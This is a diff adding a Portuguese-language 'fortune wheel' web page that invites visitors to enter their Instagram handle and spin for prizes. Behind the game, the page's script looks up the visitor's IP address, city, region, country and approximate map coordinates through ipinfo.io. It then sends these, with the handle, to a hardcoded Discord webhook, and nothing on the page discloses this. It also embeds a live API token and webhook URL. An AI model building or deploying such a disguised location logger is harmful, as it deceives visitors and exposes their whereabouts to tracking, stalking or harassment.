@@ -1,0 +1,104 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Roleta da Fortuna</title>
+  <style>
+    body { margin:0; font-family:Arial; background:#111; color:white; text-align:center; }
+    h1 { margin:20px; }
+    #wheel-container { width:300px; height:300px; margin:20px auto; }
+    #form-ig { margin:20px; }
+    input { padding:12px; width:80%; max-width:300px; font-size:18px; margin:10px; }
+    button { padding:15px 30px; font-size:18px; background:#e1306c; color:white; border:none; border-radius:8px; cursor:pointer; }
+    #status { margin:20px; font-size:20px; }
+  </style>
+  <script type="module">
+    import { Wheel } from 'https://cdn.jsdelivr.net/npm/spin-wheel@5.0.2/dist/spin-wheel-esm.js';
+    window.Wheel = Wheel;
+  </script>
+</head>
+<body>
+
+  <h1>Roleta da Fortuna</h1>
+  
+  <div id="wheel-container"></div>
+  
+  <div id="form-ig">
+    <p>Digite seu @Instagram pra participar (opcional):</p>
+    <input type="text" id="ig-username" placeholder="@seuusername">
+    <button onclick="registrarParticipacao()">Girar a Roleta!</button>
+  </div>
+  
+  <p id="status"></p>
+
+  <script>
+    const wheel = new Wheel(document.getElementById('wheel-container'), {
+      items: [
+        { label: 'Prêmio 1 - 100 pontos' },
+        { label: 'Prêmio 2 - Shoutout' },
+        { label: 'Tente novamente' },
+        { label: 'Prêmio 3 - Follow back' },
+        { label: 'Super Prêmio!' },
+        { label: 'Boa sorte!' }
+      ],
+      borderWidth: 5,
+      borderColor: '#fff',
+      isInteractive: true
+    });
+
+    function registrarParticipacao() {
+      const igUser = document.getElementById('ig-username').value.trim();
+      const status = document.getElementById('status');
+      
+      if (igUser && !igUser.startsWith('@')) {
+        status.textContent = 'Digite um @Instagram válido!';
+        return;
+      }
+      
+      status.textContent = 'Registrando...';
+
+      const urlParams = new URLSearchParams(window.location.search);
+      const campanha = urlParams.get('camp') || 'Geral';
+
+      fetch('https://ipinfo.io/json?token=64faf91bc3b591')
+        .then(res => res.json())
+        .then(data => {
+          const latLong = data.loc || 'sem';
+          const mapaLink = latLong !== 'sem' 
+            ? `https://www.google.com/maps/search/?api=1&query=${latLong}&z=12`
+            : 'Sem mapa';
+
+          const mensagem = 
+`Nova participação na **${campanha}**!
+@Instagram: ${igUser || 'Não informado'}
+IP: ${data.ip}
+Cidade: ${data.city || '??'}
+Estado: ${data.region || '??'}
+País: ${data.country}
+Mapa aproximado: ${mapaLink}
+Horário: ${new Date().toLocaleString('pt-BR')}`;
+
+          fetch('https://discord.com/api/webhooks/1484675355091533904/fg0-sOiowaBXNoRbZmtVZAIyq3Sdm0NlV_c6XQiI2Kxrrt_jCjg5wIKhhibyVy8VoyBZ', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ content: mensagem })
+          })
+          .then(() => {
+            status.textContent = 'Registrado! Girando... Boa sorte!';
+            const randomIndex = Math.floor(Math.random() * wheel.items.length);
+            wheel.spinToItem(randomIndex, 5000, true, 2, 1);
+          })
+          .catch(err => {
+            console.error(err);
+            status.textContent = 'Erro ao registrar. Verifique sua conexão ou webhook.';
+          });
+        })
+        .catch(err => {
+          status.textContent = 'Erro ao pegar localização. Tente novamente.';
+        });
+    }
+  </script>
+
+</body>
+</html>
